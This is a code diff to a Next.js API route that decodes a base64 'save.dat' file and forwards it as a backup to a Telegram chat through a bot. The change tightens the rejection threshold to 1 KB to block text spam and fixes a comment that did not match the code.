@@ -17,19 +17,19 @@ export async function GET(request) {
     // Ubah teks Base64 kembali menjadi file biner mentah
     const buffer = Buffer.from(fileData, 'base64');
 
-    // ==========================================
-    // BLOKIR JIKA FILE KURANG DARI 20 BYTES
-    // ==========================================
-    if (buffer.length < 1000) {
-      console.log(`[Ditolak] File diabaikan karena ukurannya hanya ${buffer.length} bytes.`);
-      return NextResponse.json({ error: "File ditolak: Ukuran kurang dari 20 bytes" }, { status: 400 });
+    // =======================================================
+    // BLOKIR SPAM TEKS & FILE DI BAWAH 1 KB (1024 BYTES)
+    // =======================================================
+    if (buffer.length < 1024) {
+      console.log(`[Ditolak] Spam/Teks terdeteksi. File diabaikan karena ukurannya hanya ${buffer.length} bytes (Kurang dari 1 KB).`);
+      return NextResponse.json({ error: "File ditolak: Terindikasi spam atau ukuran di bawah 1 KB" }, { status: 400 });
     }
 
     const form = new FormData();
     form.append('chat_id', TELEGRAM_CHAT_ID);
     form.append('document', buffer, { filename: 'save.dat' });
     
-    // Menambahkan info ukuran byte di caption Telegram agar lebih informatif
+    // Menambahkan info ukuran byte di caption Telegram
     form.append('caption', `📁 **Backup File save.dat Utuh dari Klien**\n📊 **Ukuran:** ${buffer.length} bytes`);
 
     const telegramUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendDocument`;
